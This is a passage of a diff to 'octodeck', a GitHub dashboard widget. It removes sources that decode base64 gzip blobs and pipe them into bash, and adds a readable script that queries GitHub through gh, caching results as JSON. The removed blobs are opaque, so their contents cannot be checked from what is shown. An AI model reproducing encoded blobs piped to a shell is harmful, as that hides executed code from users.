@@ -1,10 +1,10 @@
 widget "octodeck" {
-  meta { owl: 24; description: "GitHub control deck: inbox, review requests, repositories, Actions and profile on a home tile and full screen"; version: "0.4.0"; license: "MIT"; category: "dev" }
+  meta { owl: 24; description: "GitHub control deck: inbox, review requests, repositories, Actions and profile on a home tile and full screen"; version: "0.4.1"; license: "MIT"; category: "dev" }
   size: 6x3
   minSize: 3x2
   background: hudTheme == 1 ? #f2ece0 : hudTheme == 2 ? #060405 : transparent
   fps: (modes ?? {}).saver == true ? 10 : 30
-  requires { pacman: ["github-cli", "jq", "gzip"] }
+  requires { pacman: ["github-cli", "jq"] }
 
   strings {
     en {
@@ -12,7 +12,7 @@ widget "octodeck" {
       navDeck: "Deck"; navInbox: "Inbox"; navRepos: "Repos"; navYou: "You"
       titleConfirm: "Confirm"; titleComment: "New comment"; titleApprove: "Approve review"; titleRequest: "Request changes"
       titleIssue: "New issue"; titleRelease: "New release"; titleRepo: "New repository"; titleBio: "Edit bio"; titleStatus: "Set status"
-      loading: "Loading…"; refresh: "Refresh"; updated: "Updated"; saved: "cached"; error: "Something went wrong"; done: "Done"
+      loading: "Loading…"; working: "Working…"; refresh: "Refresh"; updated: "Updated"; saved: "cached"; error: "Something went wrong"; done: "Done"
       now: "now"; m: "m"; h: "h"; d: "d"; cancel: "Cancel"; save: "Save"; post: "Post"; submit: "Submit"; create: "Create"; publish: "Publish"
       initial: s => upper(sub(trim(s ?? ""), 0, 1))
       rel: (ts, now, dateStr) => ts == null || ts <= 0 ? "" : (now - ts) < 60 ? str.now : (now - ts) < 3600 ? "${floor((now - ts) / 60)}m" : (now - ts) < 86400 ? "${floor((now - ts) / 3600)}h" : (now - ts) < 604800 ? "${floor((now - ts) / 86400)}d" : dateStr
@@ -35,7 +35,7 @@ widget "octodeck" {
       watchLoading: "Loading pinned repositories…"; watchPartial: "Some pinned repositories are still loading or unavailable."
       watchFull: "Watchlist is full (12 repos). Unpin one first."
       connectTitle: "Connect GitHub"; connectBody: "octodeck reads and updates GitHub through the gh CLI you are signed in with. Your token stays in gh."
-      needGh: "Install the github-cli, jq and gzip packages, then tap Refresh."; signIn: "Sign in with gh"; signedIn: "I've signed in — refresh"
+      needGh: "Install the github-cli and jq packages, then tap Refresh."; signIn: "Sign in with gh"; signedIn: "I've signed in — refresh"
       connectHint: "gh asks how to sign in inside the terminal; come back and tap Refresh when done."; connectError: "GitHub request failed"; cached: "cached"
       staleWarning: "Showing cached GitHub data; refresh failed:"
       secNotifications: "Notifications"; secReviews: "Review requests"; secPrs: "My PRs"; secIssues: "Issues"; secMine: "Mine"
@@ -87,7 +87,7 @@ widget "octodeck" {
       account: "Account"; settingsAuth: "GitHub sign-in"; addScopes: "Add notifications & profile scopes"
       scopesHint: "Bio and status edits need the user scope; notifications work best with notifications. Opens gh auth refresh in a terminal."
       refreshNow: "Refresh data"; openNotifs: "Open notifications on GitHub"; signInAgain: "Sign in or switch account"; signOut: "Sign out of gh"
-      about: "About"; aboutBody: "octodeck 0.4.0 · MIT · GitHub control deck widget built with OWL"; rateLimit: "API quota"
+      about: "About"; aboutBody: "octodeck 0.4.1 · MIT · GitHub control deck widget built with OWL"; rateLimit: "API quota"
       tileKicker: "GITHUB OPS // CONTROL"; tileLive: "FEED LIVE"; tileCache: "CACHE"; tileNoLink: "NO LINK"; tileSyncing: "SYNCING"
       tileConnectHint: "TAP TO CONNECT GITHUB"; tileSyncHint: "READING GITHUB…"; tilePinHint: "PIN REPOS IN THE DECK"
       themeStd: "STD"; themePaper: "PAPER"; themeAmber: "AMBER"
@@ -102,7 +102,7 @@ widget "octodeck" {
       navDeck: "Дека"; navInbox: "Инбокс"; navRepos: "Репо"; navYou: "Профиль"
       titleConfirm: "Подтверждение"; titleComment: "Новый комментарий"; titleApprove: "Одобрить ревью"; titleRequest: "Запросить изменения"
       titleIssue: "Новый issue"; titleRelease: "Новый релиз"; titleRepo: "Новый репозиторий"; titleBio: "Изменить био"; titleStatus: "Установить статус"
-      loading: "Загрузка…"; refresh: "Обновить"; updated: "Обновлено"; saved: "кэш"; error: "Что-то пошло не так"; done: "Готово"
+      loading: "Загрузка…"; working: "Выполняется…"; refresh: "Обновить"; updated: "Обновлено"; saved: "кэш"; error: "Что-то пошло не так"; done: "Готово"
       now: "сейчас"; m: "м"; h: "ч"; d: "д"; cancel: "Отмена"; save: "Сохранить"; post: "Отправить"; submit: "Отправить"; create: "Создать"; publish: "Опубликовать"
       initial: s => upper(sub(trim(s ?? ""), 0, 1))
       rel: (ts, now, dateStr) => ts == null || ts <= 0 ? "" : (now - ts) < 60 ? str.now : (now - ts) < 3600 ? "${floor((now - ts) / 60)}м" : (now - ts) < 86400 ? "${floor((now - ts) / 3600)}ч" : (now - ts) < 604800 ? "${floor((now - ts) / 86400)}д" : dateStr
@@ -125,7 +125,7 @@ widget "octodeck" {
       watchLoading: "Загружаем закреплённые репозитории…"; watchPartial: "Часть закреплённых репозиториев ещё загружается или недоступна."
       watchFull: "В вотчлисте уже 12 репозиториев — сначала открепите один."
       connectTitle: "Подключить GitHub"; connectBody: "octodeck читает и меняет GitHub через gh CLI, под которым вы вошли. Токен остаётся в gh."
-      needGh: "Установите пакеты github-cli, jq и gzip, затем нажмите «Обновить»."; signIn: "Войти через gh"; signedIn: "Я вошёл — обновить"
+      needGh: "Установите пакеты github-cli и jq, затем нажмите «Обновить»."; signIn: "Войти через gh"; signedIn: "Я вошёл — обновить"
       connectHint: "gh спросит в терминале, как войти; вернитесь и нажмите «Обновить»."; connectError: "Запрос к GitHub не удался"; cached: "кэш"
       staleWarning: "Показаны кэшированные данные; обновить не удалось:"
       secNotifications: "Уведомления"; secReviews: "Запросы на ревью"; secPrs: "Мои PR"; secIssues: "Issues"; secMine: "Моё"
@@ -177,7 +177,7 @@ widget "octodeck" {
       account: "Аккаунт"; settingsAuth: "Вход в GitHub"; addScopes: "Добавить права notifications и profile"
       scopesHint: "Для био и статуса нужен scope user, для уведомлений — notifications. Откроет gh auth refresh в терминале."
       refreshNow: "Обновить данные"; openNotifs: "Уведомления на GitHub"; signInAgain: "Войти или сменить аккаунт"; signOut: "Выйти из gh"
-      about: "О виджете"; aboutBody: "octodeck 0.4.0 · MIT · GitHub-пульт-виджет на OWL"; rateLimit: "Лимит API"
+      about: "О виджете"; aboutBody: "octodeck 0.4.1 · MIT · GitHub-пульт-виджет на OWL"; rateLimit: "Лимит API"
       tileKicker: "GITHUB OPS // КОНТРОЛЬ"; tileLive: "ПОТОК"; tileCache: "КЭШ"; tileNoLink: "НЕТ СВЯЗИ"; tileSyncing: "СИНХРОНИЗАЦИЯ"
       tileConnectHint: "НАЖМИТЕ, ЧТОБЫ ПОДКЛЮЧИТЬ GITHUB"; tileSyncHint: "ЧИТАЕМ GITHUB…"; tilePinHint: "ЗАКРЕПИТЕ РЕПО В ДЕКЕ"
       themeStd: "СТД"; themePaper: "БУМАГА"; themeAmber: "ЯНТАРЬ"
@@ -199,6 +199,11 @@ widget "octodeck" {
   state searchText = ""
   state addRepo = ""
   state act = ""
+  state actRes = ""
+  state actRunning = false
+  state actMsg = ""
+  state actClose = false
+  state actAddPin = ""
   state confirm = ""
   state confirmLabel = ""
   state out = ""
@@ -220,145 +225,455 @@ widget "octodeck" {
   state dtab = "overview"
   state dfile = ""
   state ctxThread = ""
-  state demo = false
   state hudTheme = 0 persist
   state pressKey = ""
   state spin = 0
 
   source modes = android.modes
   source now = clock every 1m
-  source dash = cmd("base64 -d <<'OCTO_DASH' | gzip -d | bash -s --\n" + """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""" + "\nOCTO_DASH") every 5m json timeout 40s
-  source watchData = cmd("export OCTO_WATCH=${sh(toJson(watch))}; echo 'H4sIAAAAAAACA51Wf2/bNhD9X5/iyjmVnUay0wHDZsMpsqBbCwxNkQboMMcIFIm2OcuSQ1LJUsfffe9Iy3actOkGIwjJe7zffCcjLUVV8Pn4/ORdv7E4PTk/vXSbbrQMivL20pp+o5klVtKrPdMK5Gxu7y7LabNFC5prVdgRhQtRTkXX6koeCGtEd88cCC3nJZaD4YGQWpfarZcXRUii4fWKHi0DNaIBRV9w6KwKGtL9PY7W+z6JosrzJwWDIY57ZCeyoNqxHsl/lKVOj0aKtb+gtJzNkiKj6IbGEzpqZ/KmzSrp9dHLQ387oJ1YRklunglGjJWdVFdRmitqjictUoaK0pIqjE3yXGaiRovu89jdzPgggjoGOJ5UdkKA28r8tyD44ndFtOXvBzhn1LiQGXwkW9Lvyr6rrr7hplOIVqld2DPhplb39Pc1RZrCeDB8g52xQI2BeL0VCcrLLdQKrvviupL6jhYiUP1OUObZpRpB+fvfPgX464dBGIxKTZqdazjLPcpKJCBNjIRZLSDBlmh/8OI4+iuJvnSiXy7jdjTcv99v43ff5sX9vohjgdUjVAttU1hVVJJ6PWiSJknxr7wtpMY70Xt77f1lj4pkJnn7w357CTFauYB5h+KOffmyPmLgqodrxcAj0sY16YbqkotC2VLfNd31Ll2sFF2IA2fHnfDiQvDj49VntNUpYyiTJtVqblVZUKVzbhQ9Tr5IfVJWhSVka+pXynzU6obfszLHOp2oG9T4Rslbqd8l5hOu6fXBp+pqo3VemYnMji032SzRd38kxbhKxnLlCsLKUZIlPBklVW5/1UmRTs7kqJazQyCbBcVxTNB3gmepeO97+mQi0+lZmefVfHUmocz/lDGVNE13aLp0+vHtB86ALfF4fFRLuJfnZxJ9Y+wzyJxl9kzmkpsFwmT8gR10Xs6rq1ytAuU8wrxAoRQ6u6leHbZarsqioQRFiP3wta/ylZbJNMjKQroGbaxaNvAFhgrHc/6avKbOt2nLzuawN5taSCnKtl9Jizto8T/YCtHnmSOdFL4iuQmx+lKjlGiPPEPHbhHA98CfJgNmdauTOYV6hjc/AgLxiJDe/vn+PGAimysaAzC5zikakXvqnCZBRx7bHl/n8d+mLAQi3zqCbyLQab/xpk6nTpHPQnI+uQovHM1I0AwGVkIv+sQpCx9p/Rp9wgDyXlOVz92gM4xn0hju9Hbb1yt8ws9NhTwP8Ehjh71nXvNEJhhDKf3Y6eyERcx9FF4UFzqkkCj8qhbhmRh84XqdRoni+QE4+11QFOGdkazvuS37SNZsaoXGKaertoGg27DmwDMQdw35yLuDhqw33YZchpyhNd+zta/oBg4kQFCXTrqICw2jyxl/QyhT/vxT5xA0bdMJWgXI5oDqTA/frDM9bFFiiEMwwPDcb/qaogSLZYvTVV7KAmNE4h5PFDzn1Dbjqbxz8yXR1tyCHZtCixbj45skB5lvkHV7QOgmBeFZcQq6MPWQW2FTiNaB41iWbnNtLQNXsIgpY3W0UkrOGcPCHU4GroObTM1OvOFoL1krmHvCZsyGvYFx9YOGZEXjHrAm9Q1irSkHZzNqh8JdvOtQGHTCZP4U0rP8bohXjux9bh6y/wPVa3yKgdd8AuxnRPxoIsR+Hng1qGFiUqUuM4xHHvhbiv2k8IngVbzF/Kt8z30xtufFY9RaofZjAjdAOfHD0dH3DeSJ3K1kzhMFA4UtPADH9ZSps+wn+i6qztYzl1fd9hC01XuU2Mfy7dHmcUuSRbbTqdr30aMvgq1+M9XVBvLgG6E2778Vzo2r8vrDYV0+xwwtWjrDQ/fSHfm4p74gUJP7EnTURFvctIKtCcoTRE1RrkRND4GeXBZjCyuoUof4+7/p0FuSIwhc7ZwARO/rJ4RLC9x7xPPBv+q0YBkvDQAA' | base64 -d | gzip -d | bash") every 3m json timeout 40s
-  source repoData = cmd("export OCTO_REPO=${sh(selRepo)}; echo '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' | base64 -d | gzip -d | bash") every 2m json timeout 40s
+  source dash = cmd("bash -s -- <<'OCTO_DASH'\n" + """
+set -u
+umask 077
+CACHE_DIR="$HOME/.cache/octodeck"
+CACHE="$CACHE_DIR/dash.json"
+now_iso=$(date -u +%Y-%m-%dT%H:%M:%SZ)
+now_ts=$(date +%s)
+
+fallback() {
+  err="$1"
+  if [ -s "$CACHE" ]; then
+    jq --arg e "$err" --argjson ts "$now_ts" '. + {stale: true, error: $e, checked: $ts}' "$CACHE" 2>/dev/null && return 0
+  fi
+  jq -n --arg e "$err" --argjson ts "$now_ts" '{ok: false, auth: true, error: $e, ts: $ts, notifications: [], reviews: [], prs: [], issues: [], topRepos: [], languages: [], contributions: {total: 0, currentStreak: 0, longestStreak: 0, activeDays: 0, weeks: []}, errors: []}'
+}
+
+if ! command -v gh >/dev/null 2>&1; then
+  printf '{"ok":false,"auth":false,"error":"github-cli (gh) is not installed","ts":%s,"notifications":[],"reviews":[],"prs":[],"issues":[],"topRepos":[],"languages":[],"contributions":{"total":0,"currentStreak":0,"longestStreak":0,"activeDays":0,"weeks":[]},"errors":[]}\n' "$now_ts"
+  exit 0
+fi
+if ! gh auth status >/dev/null 2>&1; then
+  printf '{"ok":false,"auth":false,"error":"Not signed in to GitHub","ts":%s,"notifications":[],"reviews":[],"prs":[],"issues":[],"topRepos":[],"languages":[],"contributions":{"total":0,"currentStreak":0,"longestStreak":0,"activeDays":0,"weeks":[]},"errors":[]}\n' "$now_ts"
+  exit 0
+fi
+
+tmp=$(mktemp -d 2>/dev/null) || { fallback "Could not create a temporary folder"; exit 0; }
+trap 'rm -rf "$tmp"' EXIT
+
+GQL='query {
+  viewer {
+    login name bio avatarUrl url
+    status { message emoji }
+    followers { totalCount }
+    following { totalCount }
+    repositories(first: 100, ownerAffiliations: OWNER, privacy: PUBLIC, isFork: false, orderBy: {field: PUSHED_AT, direction: DESC}) {
+      totalCount
+      nodes { nameWithOwner description stargazerCount forkCount isArchived url primaryLanguage { name color } }
+    }
+    contributionsCollection { contributionCalendar { totalContributions weeks { contributionDays { date contributionCount } } } }
+  }
+  reviews: search(query: "is:open is:pr review-requested:@me archived:false sort:updated-desc", type: ISSUE, first: 20) {
+    issueCount
+    nodes { ... on PullRequest { number title url updatedAt isDraft reviewDecision additions deletions changedFiles mergeable repository { nameWithOwner } author { login avatarUrl } } }
+  }
+  prs: search(query: "is:open is:pr author:@me archived:false sort:updated-desc", type: ISSUE, first: 20) {
+    issueCount
+    nodes { ... on PullRequest { number title url updatedAt isDraft reviewDecision additions deletions changedFiles mergeable repository { nameWithOwner } author { login avatarUrl } } }
+  }
+  issues: search(query: "is:open is:issue assignee:@me archived:false sort:updated-desc", type: ISSUE, first: 20) {
+    issueCount
+    nodes { ... on Issue { number title url updatedAt repository { nameWithOwner } author { login } labels(first: 5) { nodes { name color } } comments { totalCount } } }
+  }
+  rateLimit { limit remaining resetAt }
+}'
+
+gh api graphql -f query="$GQL" > "$tmp/gql.json" 2> "$tmp/gql.err"
+gql_rc=$?
+if gh api 'notifications?all=false&participating=false&per_page=50' > "$tmp/notifs.json" 2> "$tmp/notifs.err"; then
+  notif_ok=1
+else
+  notif_ok=0
+  echo '[]' > "$tmp/notifs.json"
+fi
+
+if [ "$gql_rc" -ne 0 ] && ! jq -e '.data.viewer != null' "$tmp/gql.json" >/dev/null 2>&1; then
+  err=$(jq -r '.errors[0].message // empty' "$tmp/gql.json" 2>/dev/null)
+  [ -z "$err" ] && err=$(head -c 400 "$tmp/gql.err" | tr '\n\r' '  ')
+  [ -z "$err" ] && err="GitHub request failed"
+  fallback "$err"
+  exit 0
+fi
+if ! jq -e '.data.viewer != null' "$tmp/gql.json" >/dev/null 2>&1; then
+  err=$(jq -r '.errors[0].message // empty' "$tmp/gql.json" 2>/dev/null)
+  [ -z "$err" ] && err=$(head -c 400 "$tmp/gql.err" | tr '\n\r' '  ')
+  [ -z "$err" ] && err="GitHub request failed"
+  fallback "$err"
+  exit 0
+fi
+
+notif_err=$(head -c 200 "$tmp/notifs.err" | tr '\n\r' '  ')
+gql_errors=$(jq -c '.errors // []' "$tmp/gql.json" 2>/dev/null || echo '[]')
+
+jq -n --slurpfile g "$tmp/gql.json" --slurpfile n "$tmp/notifs.json" \
+  --arg updated "$now_iso" --argjson ts "$now_ts" \
+  --arg notifErr "$notif_err" --arg notifOk "$notif_ok" \
+  --argjson gqlErrors "$gql_errors" '
+  def epoch: try fromdateiso8601 catch 0;
+  def cur_streak($a):
+    (reduce ($a | reverse | .[]) as $f ({n: 0, go: true};
+      if .go and $f then .n += 1 else .go = false end) | .n);
+  def max_streak($a):
+    (reduce $a[] as $f ({n: 0, best: 0};
+      if $f then .n += 1 | .best = ([.best, .n] | max) else .n = 0 end) | .best);
+  def pr($p):
+    {repo: ($p.repository.nameWithOwner // ""), number: $p.number, title: ($p.title // ""), url: ($p.url // ""),
+     author: ($p.author.login // "ghost"), avatar: ($p.author.avatarUrl // ""),
+     updated: ($p.updatedAt // ""), ts: (($p.updatedAt // "") | epoch),
+     draft: ($p.isDraft // false), decision: ($p.reviewDecision // ""), mergeable: ($p.mergeable // ""),
+     additions: ($p.additions // 0), deletions: ($p.deletions // 0), files: ($p.changedFiles // 0)};
+  def issue($i):
+    {repo: ($i.repository.nameWithOwner // ""), number: $i.number, title: ($i.title // ""), url: ($i.url // ""),
+     author: ($i.author.login // "ghost"), updated: ($i.updatedAt // ""), ts: (($i.updatedAt // "") | epoch),
+     labels: [($i.labels.nodes // [])[]? | {name: (.name // ""), color: (.color // "")}],
+     comments: ($i.comments.totalCount // 0)};
+  $g[0].data as $d
+  | $d.viewer as $v
+  | $v.contributionsCollection.contributionCalendar as $cal
+  | ($cal.weeks | map(.contributionDays) | add // []) as $allDays
+  | ($allDays | map(.contributionCount > 0)) as $flagsAll
+  | (if (($flagsAll | length) > 0) and (($flagsAll | last) == false) then $flagsAll[:-1] else $flagsAll end) as $flagsCur
+  | ($v.repositories.nodes // []) as $owned
+  | {
+      ok: true, auth: true,
